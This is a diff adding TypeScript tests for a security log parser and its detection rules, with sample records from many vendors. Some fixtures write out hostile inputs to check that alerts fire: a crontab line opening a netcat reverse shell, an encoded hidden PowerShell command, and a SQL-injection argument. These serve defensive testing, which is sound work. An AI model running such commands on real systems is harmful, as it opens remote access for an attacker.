+    Hostname: "WKS-FIN-014.contoso.local", EventID: 4625, Channel: "Security",
+    TargetUserName: "dana.whitfield", TargetDomainName: "CONTOSO", LogonType: 3,
+    AuthenticationPackageName: "NTLM", KeyLength: 0, IpAddress: "10.44.12.61",
+    Status: "0xc000006d", SubStatus: "0xc0000064", WorkstationName: "KALI" }));
+  ok(/keyLength=0/.test(pth) && /auth=NTLM/.test(pth),
+    `3cd: the logon parser states the key length (got ${pth})`);
+  ok(firesOn("Pass-the-Hash - NTLM Network Logon with Zero Key Length", pth) === true,
+    `3cd: …and the pass-the-hash rule fires on it`);
+  // An ordinary NTLM logon that negotiated a real key must NOT fire.
+  const pthOk = parsedMessage(JSON.stringify({ EventTime: "2026-08-06 14:23:00",
+    Hostname: "WKS-FIN-015", EventID: 4624, Channel: "Security",
+    TargetUserName: "dana.whitfield", TargetDomainName: "CONTOSO", LogonType: 3,
+    AuthenticationPackageName: "NTLM", KeyLength: 128, IpAddress: "10.44.12.62" }));
+  ok(firesOn("Pass-the-Hash - NTLM Network Logon with Zero Key Length", pthOk) === false,
+    `3cd: a negotiated key length is not a pass-the-hash (got ${pthOk})`);
+
+  // Sysmon Event 1 never put the COMMAND LINE in the message, so every
+  // detection written against what was actually run was dark on the highest
+  // volume process-execution source there is.
+  const sysmon = parsedMessage(JSON.stringify({ EventTime: "2026-08-09 14:22:31",
+    Hostname: "FIN-WS-2214", Channel: "Microsoft-Windows-Sysmon/Operational", EventID: 1,
+    Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    CommandLine: "powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAA",
+    User: "CORP\\amcguire", ParentImage: "C:\\Windows\\System32\\cmd.exe" }));
+  ok(/cmd=powershell\.exe -nop -w hidden -enc /.test(sysmon),
+    `3cd: Sysmon states what was run (got ${sysmon})`);
+  ok(firesOn("Encoded PowerShell Execution", sysmon) === true,
+    `3cd: …and the encoded-PowerShell rule fires on it`);
+
+  // Cisco FMC's key-value form leaves the Snort rule name UNQUOTED, and only
+  // the quoted spelling was read — so the one text saying WHAT was detected was
+  // dropped, and the record fell to a bare "Blocked src -> dst policy=".
+  const fmc = parsedMessage("FMC: Priority=1 DeviceUUID=4f2d8a90-1c3b-11ee-9df2-b2a84d4e2a10 EventType=IntrusionEvent Classification=attempted-admin SrcIP=203.0.113.45 DstIP=10.20.4.17 SrcPort=51844 DstPort=443 Protocol=tcp Action=Blocked GID=1 SID=58722 Message=SERVER-WEBAPP Log4j JNDI remote code execution attempt");
+  ok(/Log4j JNDI remote code execution attempt/.test(fmc) && !/policy=\s*$/.test(fmc),
+    `3cd: the signature FMC matched is the record (got ${fmc})`);
+  ok(firesOn("Log4Shell / Log4j Exploit Attempt", fmc) === true,
+    `3cd: …and the Log4Shell rule fires on it`);
+  // The quoted SFIMS spelling still works — the fix added a form, not replaced one.
+  const sfims = parsedMessage('firepower SFIMS: Protocol: TCP, SrcIP: 192.168.1.100, DstIP: 10.0.0.5, SrcPort: 45123, DstPort: 80, GID: 1, SID: 2100498, Message: "GPL ATTACK_RESPONSE id check returned root", InlineResult: Blocked');
+  ok(/GPL ATTACK_RESPONSE id check returned root/.test(sfims),
+    `3cd: the quoted SFIMS form still reads its signature (got ${sfims})`);
+
+  // Three more rules that named raw keys their parser rewrites.
+  const ct = parsedMessage(JSON.stringify({ eventVersion: "1.09", eventTime: "2026-08-20T13:02:00Z",
+    eventSource: "iam.amazonaws.com", eventName: "CreateUser", awsRegion: "us-east-1",
+    sourceIPAddress: "203.0.113.66", userIdentity: { type: "IAMUser", arn: "arn:aws:iam::123456789012:user/admin",
+      accountId: "123456789012", userName: "admin" },
+    requestParameters: { userName: "bob" }, eventID: "9f2b", eventType: "AwsApiCall" }));
+  ok(firesOn("AWS IAM User Created", ct) === true,
+    `3cd: AWS IAM User Created fires on the parsed CloudTrail shape (got ${ct})`);
+
+  const k8s = parsedMessage(JSON.stringify({ kind: "Event", apiVersion: "audit.k8s.io/v1",
+    level: "Metadata", auditID: "9f2b", stage: "ResponseComplete",
+    requestURI: "/api/v1/namespaces/kube-system/secrets", verb: "list",
+    user: { username: "dev-user" }, sourceIPs: ["10.4.9.31"],
+    objectRef: { resource: "secrets", namespace: "kube-system" },
+    responseStatus: { code: 200 }, requestReceivedTimestamp: "2026-08-20T13:04:00.000Z" }));
+  ok(firesOn("Kubernetes Secret Accessed", k8s) === true,
+    `3cd: Kubernetes Secret Accessed fires on the parsed audit shape (got ${k8s})`);
+
+  const waf = parsedMessage(JSON.stringify({ timestamp: 1787064000000, formatVersion: 1,
+    webaclId: "arn:aws:wafv2:us-east-1:123456789012:regional/webacl/prod/9f",
+    terminatingRuleId: "SQLiRule", action: "BLOCK",
+    httpRequest: { clientIp: "203.0.113.7", country: "CN", uri: "/login", httpMethod: "POST",
+      headers: [{ name: "User-Agent", value: "sqlmap/1.7" }], args: "user=admin%27+OR+1%3D1" } }));
+  ok(firesOn("User Agent String Anomaly - Known Malware Tool", waf) === true,
+    `3cd: the user-agent rule reads the parsed 'ua=' spelling (got ${waf})`);
+
+  // And the precision fix: `nc ` had no left boundary, so a HIGH-severity
+  // persistence alert fired on any cron line containing "maintenance ",
+  // "instance ", "sync " or "since ".
+  const benignCron = "Aug 20 03:00:01 host CROND[9421]: (root) CMD (/opt/scripts/maintenance /etc/cron.daily/rotate)";
+  ok(firesOn("Linux Cron Persistence - Crontab Modified", benignCron) === false,
+    `3cd: "maintenance " is not netcat (fired on: ${benignCron})`);
+  const realCron = "Aug 20 03:05:11 host crontab[9422]: (root) REPLACE (root) -- entry: */5 * * * * nc -e /bin/sh 203.0.113.66 4444";
+  ok(firesOn("Linux Cron Persistence - Crontab Modified", realCron) === true,
+    `3cd: a crontab installing a netcat reverse shell still fires`);
+}
+
+// ── 3ce. Four records that named themselves and were not heard ─────────────
+{
+  // ESET writes `threat_name=`, and the capture required `threat` to be
+  // followed immediately by = or : — so the underscore made it miss, and the
+  // message then ASSERTED `threat=none`. That is not an absence but a claim: a
+  // Trojan detection reporting that there was no threat. `level` reads the same
+  // variable, so it filed at info too.
+  const eset: any = parseLogLine('<134>Aug 20 14:22:00 esetsrv ESET: event_type=Threat_Event ipv4=10.4.9.22 hostname=WKS-22 threat_type=Trojan threat_name=Win32/Agent.ABC scanner_id="On-demand scanner" object_uri="C:\\Users\\jrivera\\Downloads\\invoice.exe" action_taken="cleaned by deleting" username="ACME\\jrivera"');
+  ok(!/threat=none/.test(String(eset?.message ?? "")),
+    `3ce: a detection does not report that there was no threat (got ${eset?.message})`);
+  ok(eset?.fields?.threatName === "Win32/Agent.ABC" && eset?.level === "error",
+    `3ce: the threat ESET named, at the level a Trojan deserves (got ${eset?.level} ${eset?.fields?.threatName})`);
+  ok(/C:\\Users\\jrivera\\Downloads\\invoice\.exe/.test(String(eset?.message ?? "")),
+    `3ce: object_uri is where it was found (got ${eset?.message})`);
+  ok(!/\w+=\s(?:\w+=|$)/.test(String(eset?.message ?? "")),
+    `3ce: no empty assignments (got ${eset?.message})`);
+  // An ESET line with no readable action must NOT claim the threat was allowed.
+  const esetQuiet: any = parseLogLine('<134>Aug 20 14:23:00 esetsrv ESET: event_type=FirewallAggregated_Event ipv4=10.4.9.23 hostname=WKS-23 source_uuid=9f2c');
+  ok(esetQuiet?.action !== "allow",
+    `3ce: an anti-malware product does not report "allow" by default (got ${esetQuiet?.action})`);
+
+  // LEEF: `sev` is a NUMBER on its own 1-10 scale, and the fallback message was
+  // the vendor and the event id.
+  const leef: any = parseLogLine("LEEF:2.0|Trend Micro|Deep Security Agent|20.0.0.1|4000000|" +
+    ["cat=Intrusion Prevention", "name=Apache Struts OGNL Injection", "sev=8",
+     "src=203.0.113.7", "dst=10.4.2.20", "dstPort=443", "act=IDS:Reset", "proto=tcp"].join("\t"));
+  ok(/Apache Struts OGNL Injection/.test(String(leef?.message ?? "")),
+    `3ce: the signature LEEF named is the message, not the vendor and an id (got ${leef?.message})`);
+  ok(leef?.level === "error",
+    `3ce: sev=8 on LEEF's own 1-10 banding is high (got ${leef?.level})`);
+  // …and the low end of that scale must stay low, or the banding is decoration.
+  const leefLow: any = parseLogLine("LEEF:2.0|Trend Micro|Deep Security Agent|20.0.0.1|4000001|" +
+    ["cat=System", "name=Agent heartbeat", "sev=2", "src=10.4.2.20"].join("\t"));
+  ok(leefLow?.level === "info",
+    `3ce: sev=2 is not an alert (got ${leefLow?.level})`);
+  // A LEEF record that DOES carry msg= keeps its original message shape.
+  const leefMsg: any = parseLogLine("LEEF:2.0|IBM|QRadar|1.0|9001|" +
+    ["msg=Authentication failed", "sev=5", "src=10.1.1.5"].join("\t"));
+  ok(/Authentication failed/.test(String(leefMsg?.message ?? "")),
+    `3ce: msg= still wins when present (got ${leefMsg?.message})`);
+
+  // vCenter writes its audit trail as a bracketed sequence and none of it was
+  // read: `message` was the raw line and `user` stayed empty.
+  const vc: any = parseLogLine('<166>2026-08-20T14:02:00.114Z vcsa01 vpxd 2261 - -  Event [1234567] [1-1] [2026-08-20T14:02:00.114Z] [vim.event.PermissionAddedEvent] [info] [VSPHERE.LOCAL\\svc-backup] [Datacenter-DC1] [1234567] [Permission created for VSPHERE.LOCAL\\svc-backup on Datacenter-DC1, role Administrator, propagating true]');
+  ok(vc?.user === "VSPHERE.LOCAL\\svc-backup",
+    `3ce: vCenter names the principal who acted (got ${vc?.user})`);
+  ok(vc?.fields?.operation === "PermissionAddedEvent" && vc?.fields?.targetObject === "Datacenter-DC1",
+    `3ce: the event type and the object are columns (got ${JSON.stringify(vc?.fields)})`);
+  ok(vc?.level === "warn" && /role Administrator/.test(String(vc?.message ?? "")),
+    `3ce: granting Administrator on a datacenter is not routine (got ${vc?.level})`);
+  // An ordinary vpxd event stays at info.
+  const vcQuiet: any = parseLogLine('<166>2026-08-20T14:03:00.114Z vcsa01 vpxd 2261 - -  Event [1234568] [1-1] [2026-08-20T14:03:00.114Z] [vim.event.VmPoweredOnEvent] [info] [VSPHERE.LOCAL\\ops] [prod-web-01] [1234568] [prod-web-01 on host esx-04 in DC1 is powered on]');
+  ok(vcQuiet?.level === "info" && vcQuiet?.user === "VSPHERE.LOCAL\\ops",
+    `3ce: powering on a VM is not a permission change (got ${vcQuiet?.level})`);
+
+  // kafka.authorizer.logger writes one fixed sentence and nothing spoke it —
+  // no `src=`, no `user=`, no `msg=` for the generic extractors to find.
+  const kf: any = parseLogLine("<134>Aug 20 14:10:00 kafka-1 kafka-authorizer: [2026-08-20 14:10:00,114] INFO Principal = User:svc-etl is Denied Operation = Read from host = 203.0.113.66 on resource = Topic:LITERAL:payments-pii for request = Fetch with resourceRefCount = 1 (kafka.authorizer.logger)");
+  ok(kf?.sourceIp === "203.0.113.66" && kf?.level === "warn",
+    `3ce: a denied read states where it came from (got ${kf?.sourceIp}/${kf?.level})`);
+  ok(kf?.user === "svc-etl",
+    `3ce: the principal is the account, not "User:" plus the account (got ${kf?.user})`);
+  ok(kf?.fields?.outcome === "failure" && kf?.fields?.targetObject === "Topic:LITERAL:payments-pii",
+    `3ce: the topic denied and the outcome are columns (got ${JSON.stringify(kf?.fields)})`);
+  const kfOk: any = parseLogLine("<134>Aug 20 14:11:00 kafka-1 kafka-authorizer: [2026-08-20 14:11:00,114] DEBUG Principal = User:svc-etl is Allowed Operation = Read from host = 10.4.2.9 on resource = Topic:LITERAL:events for request = Fetch with resourceRefCount = 1 (kafka.authorizer.logger)");
+  ok(kfOk?.fields?.outcome === "success" && kfOk?.level !== "warn",
+    `3ce: an allowed read is not a denial (got ${kfOk?.level}/${JSON.stringify(kfOk?.fields?.outcome)})`);
+}
+
+// ── 3cf. A word, a pipe, three digits, and a hostname ──────────────────────
+{
+  // SAP: the separator class was `[=:\s]+`, so a BARE SPACE counted and any
+  // English sentence containing the word "user" handed over its next word.
+  // SM20's own wording produced `user=master`.
+  const sap: any = parseLogLine("<134>Aug 20 14:50:00 sapprd SAP: AU1 20260820 145000 SAPPRD 000 DDIC 001 SU01 Terminal=10.4.9.31 User master record for user JRIVERA changed: role SAP_ALL assigned");
+  ok(sap?.user === "JRIVERA",
+    `3cf: "User master record" does not name a user called master (got ${sap?.user})`);
+  ok(/SAP_ALL/.test(String(sap?.message ?? "")) && sap?.level === "warn",
+    `3cf: granting SAP_ALL is the event, and it is not routine (got ${sap?.level} ${sap?.message})`);
+  ok(!/\w+=\s(?:\w+=|$)/.test(String(sap?.message ?? "")),
+    `3cf: no empty tcode=/client= assignments (got ${sap?.message})`);
+  // An explicit key still wins, and a line with no principal names none.
+  const sapKv: any = parseLogLine("<134>Aug 20 14:51:00 sapprd SAP: AU5 Logon failed user=BADGUY tcode=SU01 client=001 Terminal=10.4.9.32");
+  ok(sapKv?.user === "BADGUY" && sapKv?.level === "warn",
+    `3cf: the explicit key is still read (got ${sapKv?.user})`);
+  // …and the same prose trap in the generic syslog path, which is where a line
+  // like this actually lands. TWO harvests of the space-separated shape had
+  // grown separate stop-lists, so a word stopped in one still arrived through
+  // the other: "for the user directory service" wrote `directory` into the user
+  // column of a record that names no principal at all. One shared list now.
+  const proseNone: any = parseLogLine("<134>Aug 20 14:52:00 sapprd SAP: AU3 RFC call succeeded for the user directory service");
+  ok(!proseNone?.user,
+    `3cf: a sentence mentioning "the user" names nobody (got ${proseNone?.user})`);
+  const proseNone2: any = parseLogLine("<134>Aug 20 14:53:00 app01 svc: warning - user session expired, no user data found");
+  ok(!proseNone2?.user,
+    `3cf: "user session" and "user data" are not accounts (got ${proseNone2?.user})`);
+  // A real space-separated principal is still harvested.
+  const proseUser: any = parseLogLine("<134>Aug 20 14:54:00 print01 cupsd: Sent 3 pages for user alice");
+  ok(proseUser?.user === "alice",
+    `3cf: a genuine "for user alice" still names alice (got ${proseUser?.user})`);
+
+  // The shared actor/verdict extractors did not treat `|` as a delimiter, and
+  // a great many products are pipe-delimited with no surrounding spaces.
+  const tan: any = parseLogLine("<134>Aug 20 14:48:00 tanium1 Tanium: TaniumAudit|user=ACME\\jrivera|action=Blocked|object=Get Process Details|source_ip=10.4.9.31|result=Success");
+  ok(tan?.user === "ACME\\jrivera",
+    `3cf: a pipe ends the username (got ${tan?.user})`);
+  // …and this is the sharper half: with no `|` terminator the verdict capture
+  // could not end at the pipe, so it skipped the real `action=Blocked` and
+  // matched the LATER `result=Success` key instead — a blocked event reporting
+  // its outcome as a success.
+  ok(!/^success$/i.test(String(tan?.action ?? "")),
+    `3cf: a blocked event does not report Success (got ${tan?.action})`);
+  // Space-delimited and JSON bodies must be untouched by that change.
+  const sp: any = parseLogLine("<134>Aug 20 14:49:00 host product action=blocked src=203.0.113.9 user=bob msg=denied");
+  ok(String(sp?.action ?? "").length > 0 && sp?.user === "bob",
+    `3cf: the space-delimited form still reads (got ${sp?.action}/${sp?.user})`);
+
+  // Ivanti Connect Secure message ids are FIVE digits; the guard — and the
+  // dispatch pre-filter's own copy of it — asked for eight, so no real ICS
+  // record ever matched that alternative.
+  const ics: any = parseLogLine("<134>Aug 20 14:36:00 vpn1 ive[9911]: 2026-08-20 14:36:00 - vpn1 - [203.0.113.90] Root::jrivera(Users)[] - AUT24326: Primary authentication failed for jrivera/AD-acme from 203.0.113.90");
+  ok(String(ics?.source ?? "") === "pulse-secure-vpn" && ics?.category === "vpn",
+    `3cf: an ICS authentication failure reaches the VPN parser (got ${ics?.parserUsed})`);
+  ok(ics?.user === "jrivera",
+    `3cf: the realm-qualified positional form still names the account (got ${ics?.user})`);
+  ok(/^(?:deny|block)/.test(String(ics?.action ?? "")) && ics?.level === "warn",
+    `3cf: a failed VPN authentication is a denial (got ${ics?.action}/${ics?.level})`);
+
+  // Meraki: the parser's guard had been widened to accept a model-number
+  // hostname and the dispatch pre-filter had not — so the parser was never
+  // called. The comment above that pre-filter predicts exactly this.
+  const mer: any = parseLogLine("<134>1 1787070600.114 MX84-BRANCH security_event ids_alerted signature=1:2025644:3 priority=1 timestamp=1787070600.114 dhost=10.4.2.20 direction=ingress protocol=tcp src=203.0.113.66:44231 dst=10.4.2.20:445 message: ET EXPLOIT Possible ETERNALBLUE MS17-010 Echo Response");
+  ok(String(mer?.source ?? "") === "meraki" && mer?.category === "ids",
+    `3cf: an IDS alert from an MX84 is a Meraki IDS alert (got ${mer?.parserUsed}/${mer?.category})`);
+  ok(mer?.sourceIp === "203.0.113.66" && mer?.destinationIp === "10.4.2.20",
+    `3cf: …with both endpoints (got ${mer?.sourceIp} → ${mer?.destinationIp})`);
+  ok(mer?.level === "error" && /ETERNALBLUE/.test(String(mer?.message ?? "")),
+    `3cf: priority 1 is the top of Meraki's scale (got ${mer?.level})`);
+  // The lower-cased hyphenated hostname the pre-filter already knew still works.
+  const mer2: any = parseLogLine("<134>1 1787070700.114 mx-branch-01 security_event ids_alerted signature=1:2019401:3 priority=2 src=203.0.113.67:1234 dst=10.4.2.21:80 message: ET POLICY suspicious download");
+  ok(String(mer2?.source ?? "") === "meraki",
+    `3cf: the hyphenated hostname still routes (got ${mer2?.parserUsed})`);
+}
+
+// ── 3cg. Two products that said almost nothing, two that said none ─────────
+{
+  // Sophos XG states the rule that fired and where the traffic came from, and
+  // the fallback message used neither: a denied inbound RDP attempt from Russia
+  // rendered as the two words "Firewall Deny".
+  const xg: any = parseLogLine('<30>device="SFW" date=2026-08-20 time=14:32:00 timezone="UTC" device_name="XGS2100" log_id=010101600001 log_type="Firewall" log_component="Firewall Rule" log_subtype="Denied" status="Deny" fw_rule_id=12 in_interface="Port2" src_ip=203.0.113.66 src_country_code=RUS dst_ip=10.4.2.20 protocol="TCP" src_port=44231 dst_port=3389 packets=1 bytes=60');
+  ok(/203\.0\.113\.66:44231/.test(String(xg?.message ?? "")) && /10\.4\.2\.20:3389/.test(String(xg?.message ?? "")),
+    `3cg: a firewall denial names what it denied (got ${xg?.message})`);
+  ok(xg?.fields?.sourceCountry === "RUS" && xg?.fields?.ruleName === "12",
+    `3cg: the rule that fired and where it came from (got ${JSON.stringify(xg?.fields)})`);
+  // Sophos writes `R1` for "no country" (a reserved/private address) — it is a
+  // placeholder, not a country, and must not be reported as one.
+  const xgLocal: any = parseLogLine('<30>device="SFW" date=2026-08-20 time=14:33:00 device_name="XGS2100" log_type="Firewall" log_subtype="Allowed" status="Allow" fw_rule_id=3 src_ip=10.4.2.9 src_country_code=R1 dst_ip=10.4.2.20 protocol="TCP" src_port=5100 dst_port=443');
+  ok(!xgLocal?.fields?.sourceCountry && !/R1/.test(String(xgLocal?.message ?? "")),
+    `3cg: R1 is Sophos' spelling of "no country" (got ${xgLocal?.fields?.sourceCountry})`);
+
+  // Snort 3's syslog output omits the `[**]` markers, so the message capture
+  // runs to `{PROTO}` and already CONTAINS the bracketed classification —
+  // which was then appended a second time.
+  const sn: any = parseLogLine('<33>Aug 20 14:34:00 ids1 snort[1122]: [1:2025644:3] "ET EXPLOIT Possible ETERNALBLUE MS17-010 Echo Response" [Classification: A Network Trojan was detected] [Priority: 1] {TCP} 203.0.113.66:44231 -> 10.4.2.20:445');
+  const snClassCount = (String(sn?.message ?? "").match(/A Network Trojan was detected/g) || []).length;
+  ok(snClassCount === 1,
+    `3cg: the classification appears once, not twice (got ${snClassCount}: ${sn?.message})`);
+  ok(/ETERNALBLUE/.test(String(sn?.message ?? "")) && sn?.level === "error",
+    `3cg: …and the signature and its priority survive (got ${sn?.level})`);
+
+  // PingFederate: only the JSON shape had a parser, and audit.log is what the
+  // product actually writes. A FAILED SSO assertion reached generic syslog.
+  const pf: any = parseLogLine("<134>Aug 20 14:38:00 pf1 PingFederate: 2026-08-20 14:38:00,114| tracking-id:9f2b| subject:jrivera| ip:203.0.113.90| app:SP-Salesforce| connectionid:acme:sp| protocol:SAML20| role:IdP| status:failure| adapterid:HTMLForm| description:Authentication failed");
+  ok(String(pf?.source ?? "") === "pingfederate" && pf?.category === "authentication",
+    `3cg: audit.log is PingFederate's own default layout (got ${pf?.parserUsed})`);
+  ok(pf?.user === "jrivera" && pf?.sourceIp === "203.0.113.90" && pf?.fields?.outcome === "failure",
+    `3cg: subject, address and outcome (got ${pf?.user}/${pf?.sourceIp}/${JSON.stringify(pf?.fields?.outcome)})`);
+  ok(pf?.level === "warn" && /SP-Salesforce/.test(String(pf?.message ?? "")),
+    `3cg: a failed federation names the service provider (got ${pf?.level})`);
+  const pfOk: any = parseLogLine("<134>Aug 20 14:39:00 pf1 PingFederate: 2026-08-20 14:39:00,114| tracking-id:9f2c| subject:jrivera| ip:10.4.2.9| app:SP-Salesforce| protocol:SAML20| role:IdP| status:success| adapterid:HTMLForm");
+  ok(pfOk?.level === "info" && pfOk?.fields?.outcome === "success",
+    `3cg: a successful assertion is not a failure (got ${pfOk?.level})`);
+  // The gate needs subject AND status — naming the product is not enough.
+  const pfNot: any = parseLogLine("<134>Aug 20 14:40:00 pf1 systemd: Started PingFederate service.");
+  ok(String(pfNot?.source ?? "") !== "pingfederate" || pfNot?.parserUsed !== "pingfederate-audit",
+    `3cg: a line that merely mentions PingFederate is not an audit record (got ${pfNot?.parserUsed})`);
+
+  // InsightIDR had no parser, so its own `priority` — the whole of its triage —
+  // went unread and a HIGH alert arrived at info.
+  const idr: any = parseLogLine(JSON.stringify({ alert_type: "Attacker Behavior Detected",
+    alert_id: "9f2b", title: "Suspicious Authentication - Ingress From Disallowed Country",
+    priority: "HIGH", created_at: "2026-08-20T14:46:00Z", disposition: "UNDECIDED",
+    actors: [{ type: "USER", name: "jrivera" }], source_ip: "203.0.113.90",
+    target_asset: "vpn1", rrn: "rrn:idr:us:acme:alert:9f2b" }));
+  ok(String(idr?.source ?? "") === "insightidr" && idr?.level === "error",
+    `3cg: HIGH is not informational (got ${idr?.parserUsed}/${idr?.level})`);
+  ok(idr?.user === "jrivera" && idr?.hostname === "vpn1" && idr?.sourceIp === "203.0.113.90",
+    `3cg: the actor, the asset and the address (got ${idr?.user}/${idr?.hostname})`);
+  // A detection product REPORTS; naming an allow/deny would state an
+  // enforcement decision InsightIDR never made.
+  ok(!idr?.action,
+    `3cg: a detection product does not render a verdict (got ${idr?.action})`);
+  const idrLow: any = parseLogLine(JSON.stringify({ alert_type: "Notable Behavior",
+    title: "First time admin activity", priority: "LOW", created_at: "2026-08-20T14:47:00Z",
+    rrn: "rrn:idr:us:acme:alert:9f2c" }));
+  ok(idrLow?.level === "info",
+    `3cg: LOW stays low, or the banding is decoration (got ${idrLow?.level})`);
+}
+
+// ── 3ch. Second formats, third fields, and one more wrong vendor ───────────
+{
+  // Abnormal's gate demanded a `severity` the product does not send — its
+  // Threat Log grades by attackType and attackedParty, not by a severity word.
+  // So a documented BEC failed it and fell through to the O365 message-trace
+  // gate, which accepts any record carrying a sender or a recipient, and an
+  // auto-remediated Billing Account Update Fraud was filed as a plain message
+  // trace at `info` under a different vendor's name.
+  const abx: any = parseLogLine(JSON.stringify({ threatId: "9f2b", abxMessageId: 1,
+    subject: "Updated wire instructions", fromAddress: "billing@invoice-acme.co",
+    toAddresses: "ap@acme.com", recipientAddress: "ap@acme.com",
+    attackType: "Billing Account Update Fraud", attackStrategy: "Impersonation: Brand",
+    attackVector: "Text", impersonatedParty: "Vendor", remediationStatus: "Auto-Remediated",
+    receivedTime: "2026-08-20T15:14:00Z", senderIpAddress: "203.0.113.66",
+    attackedParty: "VIP" }));
+  ok(String(abx?.source ?? "") === "abnormal-security",
+    `3ch: a record with Abnormal's own attackType is an Abnormal record (got ${abx?.parserUsed})`);
+  ok(abx?.level === "error" && abx?.sourceIp === "203.0.113.66",
+    `3ch: money-movement fraud against a VIP is not informational (got ${abx?.level}/${abx?.sourceIp})`);
+  ok(abx?.user === "ap@acme.com" && abx?.fields?.senderAddress === "billing@invoice-acme.co",
+    `3ch: the targeted account is ours; the sender is named, not promoted (got ${abx?.user})`);
+  // A record that DOES carry a severity still reads it, and a non-fraud attack
+  // type at low severity is not forced up to error.
+  const abxLow: any = parseLogLine(JSON.stringify({ threatId: "9f2c", attackType: "Spam",
+    severity: "low", recipientAddress: "ap@acme.com", fromAddress: "news@example.com",
+    receivedTime: "2026-08-20T15:15:00Z" }));
+  ok(abxLow?.level === "info",
+    `3ch: a low-severity spam is still low (got ${abxLow?.level})`);
+
+  // Artifactory ships TWO access formats and only the space-delimited
+  // request.log shape was handled; artifactory-access.log is pipe-delimited.
+  const art: any = parseLogLine("<134>Aug 20 15:04:00 artifactory1 artifactory: 20260820150400|9f2b|DOWNLOAD|jrivera/203.0.113.9|libs-release-local:com/acme/payments-api/1.4.0/payments-api-1.4.0.jar|442000");
+  ok(art?.user === "jrivera",
+    `3ch: the pipe-delimited access log names who took the artifact (got ${art?.user})`);
+  ok(/payments-api-1\.4\.0\.jar/.test(String(art?.message ?? "")),
+    `3ch: …and which artifact (got ${art?.message})`);
+  ok(!/\bby\s*$/.test(String(art?.message ?? "")),
+    `3ch: no dangling "by" when the account is unknown (got ${art?.message})`);
+
+  // Grafana states the account being tried in `login=` and the peer in
+  // `remote_addr=`, and neither was read.
+  const gf: any = parseLogLine('<134>Aug 20 15:08:00 grafana1 grafana: t=2026-08-20T15:08:00.114Z level=error msg="Invalid username or password" logger=authn.service error="invalid password" remote_addr=203.0.113.90 login=admin');
+  ok(gf?.user === "admin" && gf?.sourceIp === "203.0.113.90",
+    `3ch: a failed Grafana login names the account and the peer (got ${gf?.user}/${gf?.sourceIp})`);
+  ok(gf?.fields?.outcome === "failure",
+    `3ch: …and states the outcome (got ${JSON.stringify(gf?.fields)})`);
+  // An ordinary Grafana line gets no verdict invented for it.
+  const gfOk: any = parseLogLine('<134>Aug 20 15:09:00 grafana1 grafana: t=2026-08-20T15:09:00.114Z level=info msg="Request Completed" method=GET path=/api/health status=200');
+  ok(!gfOk?.action && !gfOk?.fields?.outcome,
+    `3ch: a health check is not an authentication decision (got ${gfOk?.action})`);
+
+  // RabbitMQ writes its own fixed sentence for a rejected connection, and none
+  // of the generic extractors speak it.
+  const mq: any = parseLogLine("<134>Aug 20 15:10:00 mq1 rabbitmq: 2026-08-20 15:10:00.114 [error] <0.912.0> Error on AMQP connection <0.912.0> (203.0.113.66:44231 -> 10.4.2.30:5672, state: starting): PLAIN login refused: user 'guest' - invalid credentials");
+  ok(mq?.user === "guest" && mq?.sourceIp === "203.0.113.66",
+    `3ch: a refused AMQP login names the principal and the peer (got ${mq?.user}/${mq?.sourceIp})`);
+  ok(mq?.level === "error" && mq?.category === "authentication" && mq?.fields?.outcome === "failure",
+    `3ch: the broker said [error]; it is not info (got ${mq?.level}/${mq?.category})`);
+  ok(/invalid credentials/.test(String(mq?.message ?? "")),
+    `3ch: …and why it was refused (got ${mq?.message})`);
+
+  // Snyk's WEBHOOK payload — what a SIEM actually receives — had no parser, so
+  // its own severity went unread.
+  const sy: any = parseLogLine(JSON.stringify({ project: { id: "p1", name: "acme/payments-api", origin: "github" },
+    org: { id: "o1", name: "acme" },
+    newIssues: [{ id: "SNYK-JS-LODASH-1", issueType: "vuln", pkgName: "lodash",
+      pkgVersions: ["4.17.15"], priorityScore: 900,
+      issueData: { id: "SNYK-JS-LODASH-1", title: "Prototype Pollution", severity: "critical",
+        cvssScore: 9.8, identifiers: { CVE: ["CVE-2020-8203"] }, exploitMaturity: "mature" } }] }));
+  ok(String(sy?.source ?? "") === "snyk" && sy?.level === "error",
+    `3ch: a CRITICAL Snyk finding is not informational (got ${sy?.parserUsed}/${sy?.level})`);
+  ok(sy?.fields?.cveId === "CVE-2020-8203" && sy?.fields?.cvssScore === 9.8
+     && sy?.fields?.exploitMaturity === "mature",
+    `3ch: the CVE, the score and whether an exploit exists (got ${JSON.stringify(sy?.fields)})`);
+  // A scanner REPORTS; it permits and denies nothing.
+  ok(!sy?.action,
+    `3ch: a vulnerability scanner renders no verdict (got ${sy?.action})`);
+  const syLow: any = parseLogLine(JSON.stringify({ project: { name: "acme/site" },
+    newIssues: [{ pkgName: "ms", issueData: { title: "ReDoS", severity: "low" } }] }));
+  ok(syLow?.level === "info",
+    `3ch: a low finding stays low (got ${syLow?.level})`);
+  // The existing flat API-issue parser is untouched — the two shapes are disjoint.
+  const syFlat: any = parseLogLine(JSON.stringify({ id: "SNYK-JS-MINIMIST-2", severity: "high",
+    packageName: "minimist", version: "1.2.5", title: "Prototype Pollution",
+    disclosureTime: "2026-08-20T15:00:00Z" }));
+  ok(String(syFlat?.source ?? "") === "snyk" && syFlat?.level === "error",
+    `3ch: the flat Snyk API issue object still parses (got ${syFlat?.parserUsed})`);
+}
+
+// ── 3ci. Gates that named no vendor, and two that named the wrong one ──────
+{
+  // `threat_name` + `threat_type` is what EVERY AV and SASE product calls the
+  // same pair, so the ESET gate read as "any JSON naming a threat and its
+  // type" — and a Cato Networks anti-malware BLOCK was claimed by it. Cato's
+  // own gate meanwhile keyed on `obj.cato` / `vendor: "cato"`, markers no
+  // deployment sends, so the record it should have taken was declined.
+  const cato: any = parseLogLine(JSON.stringify({ event_type: "Security",
+    event_sub_type: "Anti Malware", time: 1787076540000, src_ip: "10.4.9.22",
+    dest_ip: "203.0.113.66", src_site_name: "HQ", dest_country: "RU", action: "Block",
+    threat_name: "Trojan.GenericKD", threat_type: "Malware", threat_verdict: "Malicious",
+    file_name: "invoice.exe", user_name: "jrivera@acme.com", rule_name: "Anti-Malware Default" }));
+  ok(!/eset/i.test(String(cato?.source ?? "") + String(cato?.parserUsed ?? "")),
+    `3ci: naming a threat and its type is not an ESET marker (got ${cato?.parserUsed})`);
+  ok(/cato/i.test(String(cato?.source ?? "")) && cato?.level === "error",
+    `3ci: a blocked Trojan on a SASE fabric is not informational (got ${cato?.source}/${cato?.level})`);
